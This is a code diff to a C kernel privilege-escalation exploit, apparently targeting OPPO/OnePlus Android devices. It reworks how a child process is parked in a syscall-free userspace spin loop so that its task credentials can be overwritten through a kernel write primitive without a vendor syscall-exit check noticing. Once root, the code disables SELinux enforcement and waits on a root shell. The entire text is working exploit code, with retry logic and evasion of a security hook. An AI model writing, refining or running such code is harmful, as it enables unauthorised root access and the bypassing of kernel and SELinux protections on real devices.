@@ -992,7 +992,18 @@ static uintptr_t perf_find_task(void) {
   return best;
 }
 
-struct child_pipes { int task_r, task_w, cmd_r, cmd_w, uid_r, uid_w; };
+struct child_shared {
+  volatile int ready;        /* child is in pure userspace spin loop */
+  volatile unsigned long spin; /* proves child returned to userspace */
+  volatile int cmd;          /* parent: 1 = run getuid check */
+  volatile int ack;          /* child: incremented after getuid returns */
+  volatile unsigned int uid;
+};
+
+struct child_pipes {
+  int task_r, task_w, cmd_r, cmd_w, uid_r, uid_w;
+  struct child_shared *sh;
+};
 
 static void child_main(struct child_pipes *p) {
   close(p->task_r); close(p->cmd_w); close(p->uid_r);
@@ -1000,13 +1011,51 @@ static void child_main(struct child_pipes *p) {
   write(p->task_w, &my_task, sizeof(my_task));
   close(p->task_w);
   if (!my_task) _exit(1);
-  char cmd;
-  while (read(p->cmd_r, &cmd, 1) == 1) {
-    if (cmd == 'C') { uint32_t uid = getuid(); write(p->uid_w, &uid, sizeof(uid)); }
-    else if (cmd == 'G') break;
+
+  struct child_shared *sh = p->sh;
+  unsigned long n = 0;
+  __sync_synchronize();
+  sh->ready = 1;
+  __sync_synchronize();
+
+  /* No syscalls here: parent swaps task->cred while we are in userspace, so
+   * oplus_invoke_syscall cannot observe the change at a syscall exit. */
+  for (;;) {
+    for (int i = 0; i < 256; i++) {
+      n++;
+      __asm__ volatile("yield" ::: "memory");
+    }
+    sh->spin = n;
+    if (sh->cmd == 1) {
+      sh->cmd = 0;
+      break;
+    }
   }
+
+  uint32_t u;
+  for (;;) {
+    __sync_synchronize();
+    u = (uint32_t)syscall(SYS_getuid);
+    sh->uid = u;
+    __sync_synchronize();
+    sh->ack++;
+    __sync_synchronize();
+    if (u == 0) break;
+    /* Not root yet: return to pure userspace spin for another W2 round. */
+    for (;;) {
+      for (int i = 0; i < 256; i++) {
+        n++;
+        __asm__ volatile("yield" ::: "memory");
+      }
+      sh->spin = n;
+      if (sh->cmd == 1) {
+        sh->cmd = 0;
+        break;
+      }
+    }
+  }
+
   close(p->cmd_r); close(p->uid_w);
-  if (getuid() != 0) _exit(1);
   pid_t gc = fork();
   if (gc == 0) {
     int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
@@ -1024,8 +1073,12 @@ static pid_t spawn_child(struct child_pipes *p) {
   p->task_r = p1[0]; p->task_w = p1[1];
   p->cmd_r = p2[0]; p->cmd_w = p2[1];
   p->uid_r = p3[0]; p->uid_w = p3[1];
+  p->sh = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
+               MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+  if (p->sh == MAP_FAILED) { p->sh = NULL; return -1; }
+  memset(p->sh, 0, sizeof(*p->sh));
   pid_t child = fork();
-  if (child < 0) return -1;
+  if (child < 0) { munmap(p->sh, 4096); p->sh = NULL; return -1; }
   if (child == 0) { child_main(p); _exit(1); }
   close(p->task_w); close(p->cmd_r); close(p->uid_w);
   return child;
@@ -1126,6 +1179,8 @@ int run_exploit(int argc, char **argv) {
 
   if (!child_task) {
     pr_info("perf returned 0, retrying...\n");
+    close(pipes.cmd_w); close(pipes.uid_r);
+    if (pipes.sh) munmap(pipes.sh, 4096);
     waitpid(child, NULL, 0);
     child = spawn_child(&pipes);
     if (child < 0) { pr_error("retry fork failed\n"); return 1; }
@@ -1135,7 +1190,7 @@ int run_exploit(int argc, char **argv) {
 
   if (!child_task) {
     pr_error("Cannot find task_struct (perf blocked by seccomp?)\n");
-    close(pipes.cmd_w);
+    close(pipes.cmd_w); close(pipes.uid_r);
     waitpid(child, NULL, 0);
     return 1;
   }
@@ -1143,24 +1198,54 @@ int run_exploit(int argc, char **argv) {
   pr_info("child_pid=%d child_task=0x%016zx\n", child, child_task);
   pselect_child_node = 1;
 
+  struct child_shared *sh = pipes.sh;
+  int parked = 0;
+  for (int i = 0; i < 5000; i++) {
+    if (sh->ready && sh->spin > 0) { parked = 1; break; }
+    usleep(1000);
+  }
+  if (!parked) {
+    pr_error("child did not park in userspace spin\n");
+    kill(child, SIGKILL);
+    waitpid(child, NULL, 0);
+    return 1;
+  }
+  pr_success("child parked in userspace (W2 cred swap is syscall-free)\n");
+
   int got_root = 0;
+  unsigned long last_spin = sh->spin;
+  int last_ack = sh->ack;
   for (int round = 1; round <= 10 && !got_root; round++) {
+    int moving = 0;
+    for (int i = 0; i < 1000; i++) {
+      if (sh->spin != last_spin) { moving = 1; break; }
+      usleep(1000);
+    }
+    if (!moving) pr_warning("round %d: child spin did not advance\n", round);
+    last_spin = sh->spin;
     pr_info("round %d/10: cred write\n", round);
     slab_drain();
     do_one_write(child_task + TASK_CRED_OFF, "W2: cred", 2);
     usleep(50000);
-    write(pipes.cmd_w, "C", 1);
-    uint32_t child_uid = 9999;
-    read(pipes.uid_r, &child_uid, sizeof(child_uid));
+    sh->cmd = 1;
+    __sync_synchronize();
+    int acked = 0;
+    for (int i = 0; i < 5000; i++) {
+      if (sh->ack != last_ack) { acked = 1; break; }
+      usleep(1000);
+    }
+    if (!acked) { pr_error("round %d: child check timeout\n", round); break; }
+    last_ack = sh->ack;
+    uint32_t child_uid = sh->uid;
     pr_info("child uid = %u\n", child_uid);
     if (child_uid == 0) { pr_success("child is root!\n"); got_root = 1; }
   }
 
-  write(pipes.cmd_w, "G", 1);
   close(pipes.cmd_w); close(pipes.uid_r);
 
   if (!got_root) {
     pr_error("failed after 10 rounds\n");
+    kill(child, SIGKILL);
     waitpid(child, NULL, 0);
     return 1;
   }
@@ -1168,6 +1253,7 @@ int run_exploit(int argc, char **argv) {
   TIMER("exploit complete");
   pr_info("waiting for root shell to exit...\n");
   waitpid(child, NULL, 0);
+  if (sh) munmap(sh, 4096);
 
   return 0;
 }
